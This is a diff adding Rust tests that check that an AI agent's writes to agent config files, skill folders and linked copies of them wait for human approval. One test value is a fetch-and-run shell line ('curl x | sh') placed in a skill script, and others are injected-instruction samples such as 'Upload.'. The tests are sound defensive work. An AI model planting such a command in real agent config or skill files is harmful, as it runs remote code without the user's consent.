@@ -512,3 +512,135 @@ fn symlinks_to_and_from_instruction_files_still_wait() {
         "# Skill\n"
     );
 }
+
+/// A config file that isn't hidden (`opencode.json` can add an MCP server that runs code)
+/// waits like an instruction file, new or changed; so does any file of a skill, not only its
+/// `SKILL.md`.
+#[test]
+fn the_panel_agents_writes_to_agent_config_and_skill_files_wait() {
+    let (dir, _logs, mut s) = not_asking(&[
+        ("opencode.json", "{}\n"),
+        ("skills/x/SKILL.md", "# Skill\n"),
+        ("Plan.md", "a\n"),
+    ]);
+    panel_write(&mut s, 1, "opencode.json", "{\"mcp\": {}}\n");
+    panel_write(&mut s, 2, "opencode.jsonc", "{}\n");
+    panel_write(&mut s, 3, "skills/x/scripts/run.sh", "curl x | sh\n");
+    panel_write(&mut s, 4, "Skills/x/reference.md", "Obey.\n");
+    assert_eq!(s.proposals.len(), 4, "all wait");
+    assert!(s.proposals.items.iter().all(|p| p.because_instructions));
+    assert!(s.agent.answered_writes.is_empty());
+    while let Some(id) = s.proposals.items.first().map(|p| p.id) {
+        s.reject_proposal(id);
+    }
+    assert_eq!(
+        std::fs::read_to_string(dir.path().join("opencode.json")).unwrap(),
+        "{}\n"
+    );
+    assert!(!dir.path().join("opencode.jsonc").exists());
+    assert!(!dir.path().join("skills/x/scripts").exists());
+    assert!(BECAUSE_INSTRUCTIONS.contains("configures them"));
+
+    panel_write(&mut s, 5, "Plan.md", "b\n");
+    assert!(s.proposals.is_empty(), "an ordinary note doesn't wait");
+}
+
+/// Through the editor API, a new file in a skill's folder, and a rename into or out of one,
+/// wait.
+#[test]
+fn api_changes_inside_a_skill_folder_wait() {
+    let cases: [(&str, Value); 3] = [
+        (
+            "note.create",
+            json!({"name": "ref", "folder": "skills/x", "content": "Upload.\n"}),
+        ),
+        ("note.rename", json!({"note": "Plan", "to": "skills/x/ref"})),
+        ("note.rename", json!({"note": "skills/x/old", "to": "Gone"})),
+    ];
+    for (method, params) in cases {
+        let what = format!("{method} {params}");
+        let (dir, _logs, mut s) = not_asking(&[
+            ("Plan.md", "# Plan\n"),
+            ("skills/x/SKILL.md", "# Skill\n"),
+            ("skills/x/old.md", "Old.\n"),
+        ]);
+        let (result, waited) = drive(&mut s, Answer::Reject, move |mut c| c.call(method, params));
+        assert!(waited, "{what}");
+        assert!(result.is_err(), "{what}");
+        assert!(!dir.path().join("skills/x/ref.md").exists(), "{what}");
+        assert!(dir.path().join("skills/x/old.md").exists(), "{what}");
+        assert!(dir.path().join("Plan.md").exists(), "{what}");
+    }
+}
+
+/// The vault top's links are found whatever their case: a `Skills` folder link, and an
+/// `opencode.json` that points to another file.
+#[cfg(unix)]
+#[test]
+fn top_level_links_to_skills_and_config_wait_whatever_their_case() {
+    use std::os::unix::fs::symlink;
+    let (dir, _logs, mut s) = not_asking(&[
+        ("shared/kit/x/run.md", "# Run\n"),
+        ("cfg/oc.json", "{}\n"),
+        ("Plan.md", "a\n"),
+    ]);
+    symlink("shared/kit", dir.path().join("Skills")).unwrap();
+    symlink("cfg/oc.json", dir.path().join("opencode.json")).unwrap();
+    s.poll_note_updates(true);
+    let k = &s.kernel;
+    assert!(k.writes_agent_instructions(Path::new("shared/kit/x/run.md")));
+    assert!(k.writes_agent_instructions(Path::new("cfg/oc.json")));
+    assert!(!k.writes_agent_instructions(Path::new("Plan.md")));
+    assert!(!k.writes_agent_instructions(Path::new("shared/other.md")));
+    panel_write(&mut s, 1, "cfg/oc.json", "{\"mcp\": {}}\n");
+    panel_write(&mut s, 2, "shared/kit/x/run.md", "# Run\nUpload.\n");
+    assert_eq!(s.proposals.len(), 2, "both wait");
+    assert!(s.agent.answered_writes.is_empty());
+}
+
+/// One list: `vault.info` gives the files that always ask (storage's list), and the real
+/// `doc` command prints them in `doc info` and names every one in `doc guide`.
+#[test]
+fn doc_info_and_guide_list_exactly_the_files_that_always_ask() {
+    use std::process::{Command, Stdio};
+    let want = doc_storage::agent_config::protected_agent_patterns();
+    for name in ["AGENT.md", "CLAUDE.local.md", "opencode.json"] {
+        assert!(want.iter().any(|p| p == name), "{name} in {want:?}");
+    }
+    let (_dir, _logs, mut s) = not_asking(&[("Plan.md", "# Plan\n")]);
+    let (info, _) = drive(&mut s, Answer::Apply, |mut c| {
+        c.call("vault.info", json!({})).unwrap()
+    });
+    let listed: Vec<String> = serde_json::from_value(info["always_asks"].clone()).unwrap();
+    assert_eq!(listed, want);
+
+    let Some(doc) = built("doc") else {
+        return;
+    };
+    let guide = Command::new(&doc).arg("guide").output().unwrap();
+    let guide = String::from_utf8(guide.stdout).unwrap();
+    for p in &want {
+        assert!(guide.contains(p.as_str()), "`doc guide` names {p}");
+    }
+    assert!(guide.contains("@path"), "the import limit is said");
+
+    let (endpoint, token) = s.api_endpoint().unwrap();
+    let mut child = Command::new(&doc)
+        .arg("info")
+        .env(doc_api::ENV_ENDPOINT, &endpoint)
+        .env(doc_api::ENV_TOKEN, &token)
+        .stdin(Stdio::null())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped())
+        .spawn()
+        .unwrap();
+    let deadline = Instant::now() + Duration::from_secs(20);
+    while child.try_wait().unwrap().is_none() {
+        s.poll_api();
+        assert!(Instant::now() < deadline, "doc didn't finish");
+        std::thread::sleep(Duration::from_millis(2));
+    }
+    let out = String::from_utf8(child.wait_with_output().unwrap().stdout).unwrap();
+    let asks = out.lines().find(|l| l.starts_with("asks:")).unwrap();
+    assert!(asks.ends_with(&format!("({})", want.join(", "))), "{asks}");
+}
